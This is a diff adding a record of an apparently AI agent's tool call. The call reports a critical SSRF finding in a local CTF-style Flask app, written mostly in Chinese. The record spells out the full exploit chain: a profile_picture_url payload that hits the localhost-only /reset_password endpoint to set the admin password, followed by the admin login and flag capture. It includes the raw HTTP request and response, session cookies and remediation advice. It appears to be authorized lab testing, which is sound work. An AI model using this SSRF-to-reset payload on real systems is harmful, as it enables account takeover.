@@ -1,0 +1,13 @@
+# Action Call Record
+
+## Action
+
+- Name: directly_call_tool
+- Human Readable Thought: 
+
+## Params
+
+```json
+{"@action":"directly_call_tool","directly_call_tool_name":"cybersecurity-risk","directly_call_tool_params":{"evidence":"SSRF 响应回显已保存图片文件名 reset_passwordusernameadminnewpasswordNewAdmin123；admin 登录 302 + Set-Cookie: session=eyJ1c2VybmFtZSI6ImFkbWluIn0.aw49nA.X4SgSeXshK5PSKnOfs1TDzKxxqc；admin /profile 回显 flag{335dd283-b8ce-4c22-b1d1-245c3f032575}。","parameter":"profile_picture_url (POST /profile)","payload":"http://127.0.0.1/reset_password?username=admin\u0026newpassword=NewAdmin123!","reproduction":"1) GET / 得知端点清单，POST /register 注册普通用户 pwner01，POST /login 取得会话；2) 以该会话 POST /profile，表单 profile_picture_url=http://127.0.0.1/reset_password?username=admin\u0026newpassword=NewAdmin123!（注意容器内服务监听 80 端口，写 32933 会失败），响应 200 并回显 \u003cimg src=\"/static/uploads/reset_passwordusernameadminnewpasswordNewAdmin123\"\u003e，证明服务端确实发起了该请求；3) POST /login username=admin\u0026password=NewAdmin123! 返回 302 Location: /profile 并下发 admin 会话 cookie；4) 以 admin 会话 GET /profile 页面回显 flag{335dd283-b8ce-4c22-b1d1-245c3f032575}。对照：宿主机直接 GET /reset_password 返回 403 Unauthorized，带 X-Forwarded-For/X-Real-IP/Host: localhost 仍 403，证明绕过点确为服务端 SSRF。","request":"POST /profile HTTP/1.1\r\nHost: 127.0.0.1:32933\r\nCookie: session=eyJ1c2VybmFtZSI6InB3bmVyMDEifQ.aw49FQ.irRes86EuhsMrcTeJwnyxbhzK9A\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 156\r\n\r\nemail=p%40example.com\u0026first_name=P\u0026last_name=W\u0026profile_picture_url=http%3A%2F%2F127.0.0.1%2Freset_password%3Fusername%3Dadmin%26newpassword%3DNewAdmin123%21","response":"HTTP/1.1 200 OK\r\nServer: Werkzeug/3.0.6 Python/3.8.20\r\nContent-Type: text/html; charset=utf-8\r\n\r\n... \u003ch3\u003eCurrent Profile Picture:\u003c/h3\u003e\r\n    \u003cimg src=\"/static/uploads/reset_passwordusernameadminnewpasswordNewAdmin123\" alt=\"Profile Picture\"\u003e\r\n...","severity":"critical","solution":"禁止由用户控制服务端请求目标：对 profile_picture_url 实施协议/主机白名单，解析后校验目标 IP 不得为回环、内网或云元数据地址，并禁用重定向；/reset_password 不应仅以来源 IP 作为鉴权，应要求管理员会话或一次性签名令牌，并在重置后强制失效旧会话。","summary":"登录后的普通用户可在 POST /profile 的 profile_picture_url 字段填入任意 URL，服务端（Flask 容器内）会用该 URL 发起请求并把响应落盘到 /static/uploads/。利用该 SSRF 可从容器内部 127.0.0.1:80 访问标注“仅 localhost 可访问”的 GET /reset_password，无条件重置任意用户（含 admin）的密码，进而以 admin 身份登录获取 flag{335dd283-b8ce-4c22-b1d1-245c3f032575}。宿主机直连该接口因容器内 remote_addr 为 docker 网关而返回 403，说明该访问控制只依赖来源 IP，极易被服务端请求绕过。","target":"http://127.0.0.1:32933","title":"profile_picture_url 服务端请求伪造(SSRF)导致 admin 账号被接管 / SSRF in profile_picture_url leading to admin account takeover","type":"ssrf"},"identifier":"report_ssrf_admin_takeover"}
+```
+
